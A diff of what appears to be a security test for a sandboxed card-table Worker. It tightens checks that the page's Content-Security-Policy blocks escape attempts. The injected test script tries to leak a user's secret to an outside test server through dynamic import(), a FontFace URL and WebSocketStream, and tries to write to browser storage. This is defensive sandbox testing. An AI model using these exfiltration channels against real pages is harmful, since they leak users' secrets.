@@ -539,19 +539,20 @@ const scanRaw = (page, o) => page.evaluate((o) => {
     console.log(`  recorded: left in the Worker — WebSocketStream ${s['typeof WebSocketStream']}, FontFace ${s['typeof FontFace']} (self.fonts ${s['typeof fonts']}), navigator.storage.getDirectory ${s['navigator.storage.getDirectory']}, navigator.locks ${s['navigator.locks']}, close ${s['typeof close']}, dispatchEvent ${s['typeof dispatchEvent']}`);
   }
 
-  section("Escapes: reaching a server — dynamic import() (README's honest limit), and any API the Worker left");
+  section("Escapes: reaching a server — dynamic import() (refused by the page policy, D330), and any API the Worker left");
   {
     const leakOf = (k) => `encodeURIComponent(t.secret[${J(BOB)}].text) + '&via=${k}'`;
     await run(`import('http://${leak.origin}/imp.js?leak=' + ${leakOf('import')}).then(() => 0, () => 0);
       try { new FontFace('qz', 'url(http://${leak.origin}/font?leak=' + ${leakOf('font')} + ')').load().catch(() => 0); } catch (e) { console.log('QZNET font ' + e.message); }
       try { const w = new WebSocketStream('ws://${leak.origin}/wss?leak=' + ${leakOf('wss')}); w.opened.catch(() => 0); w.closed.catch(() => 0); } catch (e) { console.log('QZNET wss ' + e.message); }
       try { navigator.storage.getDirectory().then((d) => d.getFileHandle('qz-kept', { create: true })).then(() => console.log('QZOPFS kept a file'), (e) => console.log('QZOPFS ' + e.message)); } catch (e) { console.log('QZOPFS ' + e.message); }`);
-    await until(() => leak.hits.length >= 3, 5000);
+    await until(() => leak.hits.length >= 3, 3000);
     await h.sleep(500);
     console.log(`  the server outside the table got: ${J(leak.hits)}`);
     const via = (k) => leak.hits.some((u) => u.includes(`via=${k}`) && u.includes(MK.bobSecret));
-    ok(via('import') && /dynamic `import\(\)` can't be removed/.test(require('fs').readFileSync(require('path').join(h.APP_ROOT, 'cardtable/README.md'), 'utf8')),
-      "recorded: dynamic import() still reaches a server (here with Bob's secret in its URL) — the limit README's honest limits state");
+    // D330: the Worker starts from a blob, so the page's Content-Security-Policy is its own, and import() loads
+    // script from this site and the library files that policy lists alone (t-audit-page (5) asks the CDN for another). Before, this row RECORDED the leak (Bob's secret in the URL).
+    ok(!via('import') && leak.hits.length === 0, `D330: a dynamic import() of a server outside the table is refused by the page's policy — Bob's secret reaches nobody (${J(leak.hits)})`);
     await until(() => wlog.some((x) => x.startsWith('QZOPFS')), 3000);
     const left = [via('font') && 'FontFace (to a server)', via('wss') && 'WebSocketStream (to a server)', wlog.includes('QZOPFS kept a file') && 'navigator.storage.getDirectory (kept a file)'].filter(Boolean);
     ok(!left.length, `beyond dynamic import(), no network or storage API is left (README: the Worker "takes the network and storage APIs away"): ${left.join(', ') || 'none'}`);
@@ -673,7 +674,9 @@ const scanRaw = (page, o) => page.evaluate((o) => {
     }).catch((e) => console.log('QZIMP failed ' + e.message));`);
     await until(() => wlog.some((x) => x.startsWith('QZIMP ')), 5000);
     const imp = JSON.parse((wlog.find((x) => x.startsWith('QZIMP {')) || 'QZIMP {}').slice(6));
-    const SRC = String.raw`[\u0000-\u001f\u007f-\u009f] [\u0000-\u0009\u000b-\u001f\u007f-\u009f] ^[0-9a-f]{16}$ false`; // (each regex's source as core.js writes it)
+    // (each regex's source as core.js writes it: read off the module itself, in Node — CTRL grew the invisible and direction-changing characters, D324)
+    const pristine = await import(require('url').pathToFileURL(require('path').join(h.APP_ROOT, 'cardtable/core.js')).href);
+    const SRC = `${pristine.CTRL.source} ${pristine.CTRL_NL.source} ${pristine.PID_RE.source} false`;
     ok(Object.keys(imp).length === 14 && Object.entries(imp).every(([k, v]) => (k === 'text' ? v === 'Bobs deck|ab|Do not pass' : k === 'src' ? v === SRC : v === 'TypeError')),
       `D148, D168: core.js, grid.js and templates.js, imported by the script — every export it tries to change throws, compile included; the regexes keep their patterns (PID_RE refuses "not a pid"), and str() and CTRL still strip what they did (${J(imp)})`);
     ok(await rulesOn(), '(the rules are still on: the script caught each throw)');
